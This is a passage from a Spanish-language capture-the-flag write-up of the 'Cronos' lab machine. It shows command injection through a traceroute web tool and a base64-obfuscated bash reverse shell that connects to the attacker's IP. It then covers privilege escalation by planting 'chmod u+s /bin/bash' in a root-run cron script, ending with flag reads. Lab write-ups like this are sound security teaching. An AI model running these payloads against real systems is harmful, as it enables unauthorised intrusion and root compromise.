+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">command</span><span style="color:#ff7b72;font-weight:bold">=</span>id;traceroute&amp;<span style="color:#79c0ff">host</span><span style="color:#ff7b72;font-weight:bold">=</span>8.8.8.8
+</span></span></code></pre></div><p>Obteniendo como resultado que el comando se interpreta y su salida se refleja en la web:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;/<span style="color:#7ee787">form</span>&gt;
+</span></span><span style="display:flex;"><span>			uid=33(www-data) gid=33(www-data) groups=33(www-data)&lt;<span style="color:#7ee787">br</span>&gt;
+</span></span><span style="display:flex;"><span>		      &lt;<span style="color:#7ee787">p</span>&gt;&lt;<span style="color:#7ee787">a</span> href <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#a5d6ff">&#34;logout.php&#34;</span>&gt;Sign Out
+</span></span></code></pre></div><p>Ahora, para obtener una <code>reverse shell</code>, podemos utilizar la herramienta <code>penelope</code>, de la siguiente forma:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>penelope -p <span style="color:#a5d6ff">2222</span>
+</span></span></code></pre></div><p>Luego enviamos la reverse shell a través del <code>command injection</code>, como se muestra a continuación:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">command</span><span style="color:#ff7b72;font-weight:bold">=</span>printf+KGJhc2ggPiYgL2Rldi90Y3AvMTAuMTAuMTQuMTg3LzIyMjIgMD4mMSkgJg<span style="color:#ff7b72;font-weight:bold">==</span>|base64+-d|bash;traceroute&amp;<span style="color:#79c0ff">host</span><span style="color:#ff7b72;font-weight:bold">=</span>8.8.8.8
+</span></span></code></pre></div><p>Y recibimos la consola interactiva:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>➤  🏠 Main Menu <span style="color:#ff7b72;font-weight:bold">(</span>m<span style="color:#ff7b72;font-weight:bold">)</span> 💀 Payloads <span style="color:#ff7b72;font-weight:bold">(</span>p<span style="color:#ff7b72;font-weight:bold">)</span> 🔄 Clear <span style="color:#ff7b72;font-weight:bold">(</span>Ctrl-L<span style="color:#ff7b72;font-weight:bold">)</span> 🚫 Quit <span style="color:#ff7b72;font-weight:bold">(</span>q/Ctrl-C<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>+<span style="color:#ff7b72;font-weight:bold">]</span> <span style="color:#ff7b72;font-weight:bold">[</span>New Reverse Shell<span style="color:#ff7b72;font-weight:bold">]</span> <span style="color:#ff7b72;font-weight:bold">=</span>&gt; cronos 10.129.227.211 Linux-x86_64 👤 www-data<span style="color:#ff7b72;font-weight:bold">(</span>33<span style="color:#ff7b72;font-weight:bold">)</span> 😍️ Session ID &lt;1&gt;
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>+<span style="color:#ff7b72;font-weight:bold">]</span> ⭐ Agent deployed via /usr/bin/python3
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>+<span style="color:#ff7b72;font-weight:bold">]</span> Interacting with session <span style="color:#ff7b72;font-weight:bold">[</span>1<span style="color:#ff7b72;font-weight:bold">]</span> • PTY • Menu key F12 ⇐
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>+<span style="color:#ff7b72;font-weight:bold">]</span> Session log: /home/celero0/.penelope/sessions/cronos~10.129.227.211-Linux-x86_64/2026_12_10-21_30_17-492-www-data<span style="color:#ff7b72;font-weight:bold">(</span>33<span style="color:#ff7b72;font-weight:bold">)</span>.log
+</span></span><span style="display:flex;"><span>───────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────
+</span></span><span style="display:flex;"><span>www-data@cronos:/var/www/admin$
+</span></span></code></pre></div><p>Con la consola podemos leer el <code>user.txt</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>www-data@cronos:/var/www/admin$ cat /home/noulis/user.txt 
+</span></span><span style="display:flex;"><span>19c50ab8e68cf30194df32a44adaf6ab
+</span></span></code></pre></div><h1 id="escalada-de-privilegios">
+  Escalada de privilegios
+  <a class="heading-link" href="#escalada-de-privilegios">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>Al realizar la enumeración del sistema, buscamos qué scripts se ejecutan de forma periódica, por lo cual utilizaremos la herramienta <code>pspy</code> desde <code>penelope</code>.</p>
+<p>Primero vamos a un directorio con permisos de escritura, por ejemplo <code>/tmp</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cd /tmp
+</span></span></code></pre></div><p>Para cargar los módulos de <code>penelope</code>, primero pulsamos <code>F12</code> y, dentro del menú, con <code>modules</code> listamos los disponibles. Utilizaremos el siguiente comando:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>run upload_privesc_scripts pspy
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>•<span style="color:#ff7b72;font-weight:bold">]</span> ⤓ Downloading URL: https://github.com/DominicBreuker/pspy/releases/latest/download/pspy64
+</span></span><span style="display:flex;"><span> ⤷ <span style="color:#ff7b72;font-weight:bold">[</span><span style="color:#8b949e;font-style:italic">########################################] 100% (3.0 MBytes/3.0 MBytes) | Elapsed 0:00:00</span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>•<span style="color:#ff7b72;font-weight:bold">]</span> ⇥ Uploading to /tmp
+</span></span><span style="display:flex;"><span> ⤷ <span style="color:#ff7b72;font-weight:bold">[</span><span style="color:#8b949e;font-style:italic">########################################] 100% (3.0 MBytes/3.0 MBytes) | Elapsed 0:00:00</span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>+<span style="color:#ff7b72;font-weight:bold">]</span> Uploaded /tmp/pspy64
+</span></span></code></pre></div><p>Ahora podemos correr <code>pspy</code>, como se muestra:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sessions <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex;"><span>./pspy
+</span></span><span style="display:flex;"><span>2026/12/11 04:39:09 CMD: <span style="color:#79c0ff">UID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">0</span>     <span style="color:#79c0ff">PID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">1</span>      | /sbin/init 
+</span></span><span style="display:flex;"><span>2026/12/11 04:40:01 CMD: <span style="color:#79c0ff">UID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">0</span>     <span style="color:#79c0ff">PID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">2160</span>   | /bin/sh -c php /var/www/laravel/artisan schedule:run &gt;&gt; /dev/null 2&gt;&amp;<span style="color:#a5d6ff">1</span> 
+</span></span><span style="display:flex;"><span>2026/12/11 04:40:01 CMD: <span style="color:#79c0ff">UID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">0</span>     <span style="color:#79c0ff">PID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">2159</span>   | /bin/sh -c php /var/www/laravel/artisan schedule:run &gt;&gt; /dev/null 2&gt;&amp;<span style="color:#a5d6ff">1</span> 
+</span></span><span style="display:flex;"><span>2026/12/11 04:40:01 CMD: <span style="color:#79c0ff">UID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">0</span>     <span style="color:#79c0ff">PID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">2158</span>   | /usr/sbin/CRON -f 
+</span></span><span style="display:flex;"><span>2026/12/11 04:40:01 CMD: <span style="color:#79c0ff">UID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">0</span>     <span style="color:#79c0ff">PID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">2163</span>   | grep columns 
+</span></span><span style="display:flex;"><span>2026/12/11 04:40:01 CMD: <span style="color:#79c0ff">UID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">0</span>     <span style="color:#79c0ff">PID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">2162</span>   | sh -c stty -a | grep columns 
+</span></span><span style="display:flex;"><span>2026/12/11 04:40:01 CMD: <span style="color:#79c0ff">UID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">0</span>     <span style="color:#79c0ff">PID</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">2161</span>   | sh -c stty -a | grep columns 
+</span></span></code></pre></div><p>Vemos que se ejecuta el script <code>/var/www/laravel/artisan</code> como el usuario privilegiado <code>root</code>.</p>
+<p>Por lo cual comprobamos si tenemos permisos para modificar el archivo; en ese caso podríamos conseguir ejecución de comandos como el usuario <code>root</code>.</p>
+<p>Para ello hacemos el siguiente comando:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>www-data@cronos:/tmp$ ls -la /var/www/laravel/artisan
+</span></span><span style="display:flex;"><span>-rwxr-xr-x <span style="color:#a5d6ff">1</span> www-data www-data <span style="color:#a5d6ff">1646</span> Apr  <span style="color:#a5d6ff">9</span>  <span style="color:#a5d6ff">2017</span> /var/www/laravel/artisan
+</span></span></code></pre></div><p>Vemos que somos propietarios del script <code>artisan</code>, por lo cual podemos agregar el siguiente payload para ejecutar un comando a nivel de sistema:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">&lt;?</span>php
+</span></span><span style="display:flex;"><span>system(<span style="color:#a5d6ff">&#39;comando&#39;</span>);
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-weight:bold;font-style:italic">?&gt;</span><span style="color:#f85149">
+</span></span></span></code></pre></div><p>Con esto podemos asignarle el bit <code>SUID</code> a <code>/bin/bash</code>, y así poder obtener acceso como <code>root</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#!/usr/bin/env php
+</span></span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">&lt;?</span>php
+</span></span><span style="display:flex;"><span>system(<span style="color:#a5d6ff">&#39;chmod u+s /bin/bash&#39;</span>);
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">/*
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">|--------------------------------------------------------------------------
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">| Register The Auto Loader
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">|--------------------------------------------------------------------------
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">|
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">| Composer provides a convenient, automatically generated class loader
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">| for our application. We just need to utilize it! We&#39;ll require it
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">| into the script here so that we do not have to worry about the
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">| loading of any our classes &#34;manually&#34;. Feels great to relax.
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">|
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">*/</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72">require</span> <span style="color:#79c0ff;font-weight:bold">__DIR__</span><span style="color:#ff7b72;font-weight:bold">.</span><span style="color:#a5d6ff">&#39;/bootstrap/autoload.php&#39;</span>;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#79c0ff">$app</span> <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#ff7b72">require_once</span> <span style="color:#79c0ff;font-weight:bold">__DIR__</span><span style="color:#ff7b72;font-weight:bold">.</span><span style="color:#a5d6ff">&#39;/bootstrap/app.php&#39;</span>;
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">...</span>
+</span></span></code></pre></div><p>Ahora, si esperamos un tiempo a que se ejecute la tarea programada, vemos que <code>/bin/bash</code> tiene el bit <code>SUID</code> activo:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>www-data@cronos:/tmp$ ls -la /bin/bash
+</span></span><span style="display:flex;"><span>-rwsr-xr-x <span style="color:#a5d6ff">1</span> root root <span style="color:#a5d6ff">1037528</span> Jun <span style="color:#a5d6ff">24</span>  <span style="color:#a5d6ff">2016</span> /bin/bash
+</span></span></code></pre></div><p>Por lo cual con el siguiente comando ya tenemos acceso privilegiado y podemos leer la <code>root.txt</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>www-data@cronos:/tmp$ bash -p
+</span></span><span style="display:flex;"><span>bash-4.3# id
+</span></span><span style="display:flex;"><span><span style="color:#79c0ff">uid</span><span style="color:#ff7b72;font-weight:bold">=</span>33<span style="color:#ff7b72;font-weight:bold">(</span>www-data<span style="color:#ff7b72;font-weight:bold">)</span> <span style="color:#79c0ff">gid</span><span style="color:#ff7b72;font-weight:bold">=</span>33<span style="color:#ff7b72;font-weight:bold">(</span>www-data<span style="color:#ff7b72;font-weight:bold">)</span> <span style="color:#79c0ff">euid</span><span style="color:#ff7b72;font-weight:bold">=</span>0<span style="color:#ff7b72;font-weight:bold">(</span>root<span style="color:#ff7b72;font-weight:bold">)</span> <span style="color:#79c0ff">groups</span><span style="color:#ff7b72;font-weight:bold">=</span>33<span style="color:#ff7b72;font-weight:bold">(</span>www-data<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>bash-4.3# cat /root/root.txt  
+</span></span><span style="display:flex;"><span>4d20016e515f99f052ddabbbabb0e688
+</span></span></code></pre></div><h1 id="conclusión">
+  Conclusión
+  <a class="heading-link" href="#conclusi%c3%b3n">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>En <strong>Cronos</strong>, el vector de entrada no está en el servidor web por defecto, sino en el servicio <code>DNS</code> expuesto: una resolución inversa con <code>dig</code> revela el dominio <code>cronos.htb</code>, y a partir de él un fuzzing de subdominios con <code>ffuf</code> descubre <code>admin.cronos.htb</code>, que aloja un panel de login vulnerable a inyección SQL. Con un payload de <code>SQLi</code> se evade la autenticación y se accede a una herramienta web (<em>Net Tool v0.1</em>) que ejecuta <code>traceroute</code> sin sanitizar la entrada, lo que permite explotar un <strong>Command Injection</strong> y obtener una reverse shell como <code>www-data</code>.</p>
+<p>Para la escalada a <code>root</code>, el análisis de procesos con <code>pspy</code> revela una tarea <code>cron</code> que ejecuta el <code>artisan</code> de Laravel (<code>/var/www/laravel/artisan</code>) como <code>root</code>. Dado que ese archivo es propiedad de <code>www-data</code>, se modifica para asignar el bit <code>SUID</code> a <code>/bin/bash</code>, obteniendo así una shell con privilegios de <code>root</code>.</p>
+<p>En resumen, la máquina pone a prueba la enumeración de servicios DNS para ampliar la superficie de ataque, la explotación de inyección SQL para saltarse controles de autenticación, la inyección de comandos sobre una aplicación web que confía en la entrada del usuario, y el abuso de una tarea programada que ejecuta como <code>root</code> un archivo modificable por un usuario sin privilegios.</p>
+
+      </div>
+
+
+      <footer>
+        <nav class="prevnext" aria-label="Más writeups">
+    <a class="prevnext-link prev" href="/posts/altered/">
+      <span class="prevnext-label">Writeup anterior</span>
+      <span class="prevnext-name">Altered</span>
+      <span class="diff diff-hard">Hard</span>
+    </a>
+  </nav>
+        
+
+
+        
+        
+        
+        
+        
+        
+        
+      </footer>
+    </article>
+    
+  <aside class="toc-side" aria-label="Contenido de la página">
+    <p class="toc-side-title">Contenido</p>
+    <nav >
+  <ul>
+    <li><a href="#introducción">Introducción</a></li>
+    <li><a href="#enumeración-nmap">Enumeración Nmap</a></li>
+    <li><a href="#enumeración-dns">Enumeración DNS</a></li>
+    <li><a href="#enumeración-http">Enumeración HTTP</a></li>
+    <li><a href="#bypass-de-login-mediante-sqli">Bypass de Login mediante SQLi</a></li>
+    <li><a href="#command-injection">Command Injection</a></li>
+    <li><a href="#escalada-de-privilegios">Escalada de privilegios</a></li>
+    <li><a href="#conclusión">Conclusión</a></li>
+  </ul>
+</nav>
+  </aside>
+   </div>
+
+    
+  </section>
+
+    </div>
+
+    <footer class="footer">
+  <section class="container">
+    ©
+    
+      2025 -
+    
+    2026
+     Celero0 
+    ·
+    
+    Desarrollado por <a href="https://gohugo.io/" target="_blank" rel="noopener">Hugo</a> & <a href="https://github.com/luizdepra/hugo-coder/" target="_blank" rel="noopener">Coder</a>.
+    
+  </section>
+</footer>
+
+  </main>
+
+  
+
+  
+  
+  <script src="/js/coder.min.6ae284be93d2d19dad1f02b0039508d9aab3180a12a06dcc71b0b0ef7825a317.js" integrity="sha256-auKEvpPS0Z2tHwKwA5UI2aqzGAoSoG3McbCw73gloxc="></script>
+  
+
+  
+  
+  
+  <script src="/js/gestures.min.6cbd91590032e7f15addfe0af40403b55908afeef98fe1be098e196656366619.js" integrity="sha256-bL2RWQAy5/Fa3f4K9AQDtVkIr&#43;75j&#43;G&#43;CY4ZZlY2Zhk="></script>
+  
+  
+  
+  
+  <script src="/js/site.min.4a5972af674fffe01d78ff3f6e7c316e21f05f930e5ce976b71685fb2c238df3.js" integrity="sha256-Sllyr2dP/&#43;AdeP8/bnwxbiHwX5MOXOl2txaF&#43;ywjjfM="></script>
+  
+  
+
+  
+
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+</body>
+</html>
